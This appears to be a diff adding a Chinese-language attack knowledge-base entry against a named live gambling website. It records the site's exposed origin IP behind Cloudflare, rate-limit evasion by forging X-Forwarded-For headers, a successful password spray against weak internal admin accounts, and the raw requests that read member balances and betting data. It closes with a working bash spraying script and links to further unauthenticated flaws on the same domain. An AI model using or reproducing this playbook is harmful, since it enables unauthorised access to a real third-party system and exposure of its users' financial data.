@@ -1,0 +1,123 @@
+# xin99vip.com 内部管理后台弱口令 → level=5 Bearer token → 成员数据读取
+
+## 一、暴露面与前置
+
+- 公网入口：https://xin99vip.com（Cloudflare 前置）
+- **真实源站**：107.149.105.189:80（nginx，无 Cloudflare 回源校验；按 Host 头返回现役 SPA）
+- 内部后台 API 前缀：/internal/admin/v1/legacy/**
+- 域内还并存：/internal/player/v1/**（玩家侧）、CMS 侧 /api/**
+
+前置条件
+1. 能直连源站 107.149.105.189:80（Host: xin99vip.com）。
+2. 客户端逐请求伪造 `X-Forwarded-For`（源站按 XFF 做失败计数，同客户端共享限速会被打穿）。
+3. **按用户名的 5 次失败锁仍然生效**，不能对同一账号硬刷，只能横向换账号名。
+
+## 二、登录请求
+
+```
+POST /internal/admin/v1/legacy/auth/login HTTP/1.1
+Host: xin99vip.com
+Content-Type: application/json
+X-Forwarded-For: 198.51.100.43
+
+{"username":"desk_1_2","password":"123456"}
+```
+
+响应（命中）：
+
+```
+HTTP/1.1 200 OK
+{"code":1000,"message":"success","data":{
+  "username":"desk_1_2",
+  "nickname":"system",
+  "level":"5",
+  "token":"<REDACTED>",
+  "expires_at":1793761727}}
+```
+
+说明：`nickname` 为 `system`，`level=5`，属于内部兜底代理账号；token 有效期约一周（expires_at 为
+Unix 秒）。返回体是 `code/message/data` 三段式（code=1000 为成功，1001 为无权）。
+
+## 三、凭 token 验权
+
+```
+POST /internal/admin/v1/legacy/member/info/page HTTP/1.1
+Host: xin99vip.com
+Authorization: Bearer <REDACTED>
+Content-Type: application/json
+
+{"page":1,"pageSize":100}
+```
+
+响应：
+
+```
+HTTP/1.1 200 OK
+{"code":1000,"message":"success","data":{
+  "list":[{"username":"probe1530r3","nickname":"probe1530r3",
+           "ye":"0.00","yxtz":0,
+           "regdate":"2026-11-03T14:42:21.000Z",
+           "session_online":0}],
+  "pagination":{"page":1,"size":20,"total":1}}}
+```
+
+字段语义：`ye`=余额、`yxtz`=有效投注、`regdate`=注册时间、`session_online`=是否在线。
+（服务端会把 pageSize 钳到 size=20。）
+
+## 四、权限边界（重要，别过度声称）
+
+同一 token 实测：
+
+| 接口 | 结果 |
+|---|---|
+| /internal/admin/v1/legacy/member/info/page | 200，可读成员 |
+| /internal/admin/v1/legacy/ops/usdt/page | 403 {"code":1001,"message":"无权访问"} |
+| /internal/admin/v1/legacy/member/info/update | 403 |
+| /internal/admin/v1/legacy/ops/support/page | 403 |
+| CMS /api/auth/admin/login、/api/auth/login（复用该凭据） | 401 |
+
+结论：level=5 只覆盖成员只读面，**不覆盖财务/充值审核/资料修改**，也不跨系统复用。
+
+## 五、喷洒过程与限速实测
+
+- 未伪造 XFF 时：直连源站的新用户名请求也会 429（共享失败计数）。
+- 逐请求伪造 XFF 后：44 次喷洒只有个别 429（按用户名锁），
+  `desk_1_2/123456` 在第 43 次请求命中。
+- 同批 10 个候选账号 × 4 口令（123456 / 888888 / abc123 / 账号同名）全部未命中。
+
+## 六、复现脚本（bash）
+
+```bash
+ORIGIN=107.149.105.189; DOMAIN=xin99vip.com; IFACE=$(ipconfig getifaddr en1)
+
+# 0) 源站确认
+curl --noproxy '*' --interface "$IFACE" -s -o /dev/null -w '%{http_code}\n' \
+     "http://$ORIGIN/" -H "Host: $DOMAIN"
+
+# 1) 喷洒（串行，每次换 XFF）
+i=1
+for acct in desk_1_1 desk_1_2 desk_1_3 desk_2_1 desk_2_2; do
+  for pw in 123456 888888 abc123 "$acct"; do
+    XFF="198.51.100.$(( (i % 250) + 1 ))"
+    r=$(curl --noproxy '*' --interface "$IFACE" -s -m 10 \
+      -X POST "http://$ORIGIN/internal/admin/v1/legacy/auth/login" \
+      -H "Host: $DOMAIN" -H 'Content-Type: application/json' \
+      -H "X-Forwarded-For: $XFF" \
+      -d "{\"username\":\"$acct\",\"password\":\"$pw\"}")
+    echo "$acct/$pw -> $r"
+    i=$((i+1)); sleep 0.3
+  done
+done
+```
+
+## 七、判据速查
+
+- 成功：HTTP 200 且 body 含 `"code":1000` 与 `"token"`。
+- 账号不存在/口令错：非 1000 的 code（且不签发 token）。
+- 触发限速：HTTP 429 —— 换 XFF；若仍 429，说明请求还是走了代理或该用户名已被锁。
+
+## 八、关联条目
+
+- 源站暴露与直连验证手法：kb `xin99vip-origin-ip-cf-bypass-no-ratelimit`
+- 同域玩家侧未鉴权注册 oracle：kb `xin99vip-referral-register-unauth-invite-oracle`
+- 同域 CMS 匿名客服会话：kb `cms-live-support-thread-unauth-visitor-write`
